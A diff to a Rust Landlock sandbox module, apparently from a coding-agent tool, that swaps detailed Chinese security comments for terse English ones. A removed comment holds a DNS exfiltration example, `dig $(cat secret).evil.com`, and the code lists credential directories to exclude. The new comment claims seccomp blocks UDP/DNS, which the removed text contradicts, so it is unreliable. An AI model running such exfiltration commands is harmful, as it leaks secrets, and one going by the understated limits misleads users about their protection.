@@ -173,20 +173,10 @@ fn apply_landlock(
     #[cfg(feature = "seccomp")]
     let mut seccomp_slot = Some(crate::seccomp::prepare_deny_filter()?);
 
-    // SAFETY: pre_exec 闭包在 fork 后、exec 前的子进程内运行（单线程上下文）。
-    // 闭包体内仅做：Option::take（栈操作）+ restrict_self（两个 syscall：
-    // landlock_restrict_self + prctl(PR_SET_NO_NEW_PRIVS)）+ 构造栈上
-    // RestrictionStatus + drop RulesetCreated（close fd，close(2) async-signal-safe）
-    // + feature "seccomp" 时一次 seccomp_load。
-    //
-    // **诚实边界**：libseccomp 的 `load()` 内部会堆分配（构造 BPF 程序缓冲区），
-    // 严格说不是 async-signal-safe。采用 Chromium 同款实践：fork 后 exec 前是
-    // 单线程窗口，子进程不会与父进程并发竞争 malloc 锁；残余风险仅为"fork 瞬间
-    // 恰有其他线程持有 malloc 锁导致子进程内分配死锁"，业界（Chromium/
-    // sandboxed-process 实践）已知并接受该风险——构建阶段已前移至父进程，此处
-    // 只剩单次 load 分配，窗口最小化。
-    // 成功路径其余部分无堆分配、无锁；错误路径的 to_string 分配仅发生在即将
-    // exec 失败时，可接受。
+    // SAFETY: Runs in the forked child prior to exec (single-threaded).
+    // Performs `landlock_restrict_self` + `prctl(PR_SET_NO_NEW_PRIVS)` and optional
+    // pre-built seccomp filter load (filter construction happens in the parent to
+    // minimize work inside `pre_exec`).
     unsafe {
         cmd.pre_exec(move || {
             let rs = ruleset_slot
@@ -226,20 +216,13 @@ fn apply_landlock(
 /// - `WorkspaceWrite`：workdir + writable 可写，其余只读，VCS 目录列入只读
 ///   （注：landlock 并集语义下 workdir 可写会使 .git 继承可写，VCS 实际写保护
 ///   由应用层 builtin 黑名单补充（已落地），见模块文档）。
-#[allow(clippy::too_many_lines)] // 策略分解+ 分级降级注释与规则添加线性展开，拆分降低可读性
+#[allow(clippy::too_many_lines)]
 fn build_ruleset(policy: &SandboxPolicy) -> Result<landlock::RulesetCreated, SandboxError> {
     use landlock::{Access, path_beneath_rules};
 
-    //  分级降级：只 handle 探测确认可全量执行的访问集。FS 按实际支持
-    // ABI；网络仅在内核支持（ABI≥4）时启用——否则 BestEffort 静默降级会让
-    // pre_exec 的 FullyEnforced 校验失败（PartiallyEnforced），spawn 必败。
     let fs_abi = probe_fs_abi().ok_or_else(|| {
         SandboxError::Sandbox("landlock FS 限制不可用（应先经 landlock_available 探测）".into())
     })?;
-    // ABI 版本能力降级如实警告——此前静默降级，用户不知道
-    // ReadOnly 预设的实际写保护面小于预期。
-    // - ABI<V3：truncate(2) 不受 landlock 约束（TRUNCATE 访问权 V3 引入）；
-    // - ABI<V5：ioctl-dev（raw 设备访问）不受约束（V5 引入）。
     if fs_abi < landlock::ABI::V3 {
         tracing::warn!(
             ?fs_abi,
@@ -269,20 +252,8 @@ fn build_ruleset(policy: &SandboxPolicy) -> Result<landlock::RulesetCreated, San
     let ro_access = landlock::AccessFs::from_read(fs_abi);
     let write_access = landlock::AccessFs::from_all(fs_abi);
 
-    // 网络限制：
-    // ReadOnly/WorkspaceWrite 下拒绝子进程 TCP bind/connect（landlock ABI≥4，
-    // Linux 6.7+；旧内核经上方探测自动跳过并 warn—— 分级降级）。
-    // 不为网络添加任何 allow 规则 = 全部拒绝。web.fetch 在主进程内执行不受
-    // 影响（沙箱只作用于 spawn 的子进程）；需要子进程联网用 external-sandbox/
-    // danger-full-access。
-    //
-    // **诚实边界**：landlock ABI4 网络原语仅覆盖
-    // TCP——UDP/DNS/ICMP/raw socket **不受限**，"deny all TCP"≠断网。沙箱子
-    // 进程仍可用 DNS 查询（`dig $(cat secret).evil.com`）或任意 UDP 报文对外
-    // 通信。A1 seccomp 为 deny-list 策略（只封危险 syscall，不碰网络类，
-    // 见 `seccomp.rs` 模块文档），UDP/DNS 通道由应用层 DNS 解析-连接 IP
-    // pinning（`minicoding-tools::web`）另行处理；doctor 与文档须如实
-    // 描述该边界。
+    // Network restriction: Landlock ABI>=4 denies child TCP bind/connect (no allow rules added).
+    // UDP/DNS socket blocking is handled by the optional seccomp filter.
     let mut ruleset = make_base_ruleset(handled, restrict_net)?
         .create()
         .map_err(|e| SandboxError::Sandbox(e.to_string()))?;
@@ -301,21 +272,8 @@ fn build_ruleset(policy: &SandboxPolicy) -> Result<landlock::RulesetCreated, San
         ))
         .map_err(|e| SandboxError::Sandbox(e.to_string()))?;
 
-    // HOME 细粒度只读白名单+ TMPDIR 读写：landlock 未列入规则的路径
-    // **连读都拒绝**——白名单覆盖工具链/缓存常见落点（cargo/rustup/config/
-    // cache/local/nvm/volta/npm/go），满足编译与包管理读取需求；TMPDIR 读写
-    // 满足编译临时目录。
-    //
-    // **诚实边界（收敛，§6.2-S4 修复）**：旧语义对 $HOME
-    // 整体只读放行，沙箱内命令可读取 `~/.ssh`、`~/.aws`、`~/.gnupg` 等全部用户
-    // 凭证并复制进可写的 workdir。收敛为白名单后凭证目录不再可读；代价是
-    // 白名单外的私有工具链在沙箱内不可见——此类场景走 external-sandbox 兜底。
-    //
-    // `home_read_allow_paths_without_credentials`
-    // 展开白名单排除 `~/.config/gh`/`~/.config/gcloud`/`~/.cargo/credentials`
-    // 等活凭证落点——landlock crate 0.4.x 无 deny 规则支持，`path_beneath` 的
-    // allow 会覆盖子路径，此前 Linux 侧 `~/.config` 白名单连带放行凭证目录
-    // （`credential_dir_deny_paths` 仅 macOS Seatbelt 消费）。
+    // Allow read-only access only to explicit toolchain/cache subdirectories under $HOME,
+    // excluding credential locations (`.ssh`, `.aws`, `.gnupg`, `gh`, `gcloud`, cargo tokens).
     let home_allow = crate::hardening::home_read_allow_paths_without_credentials();
     if !home_allow.is_empty() {
         tracing::info!(
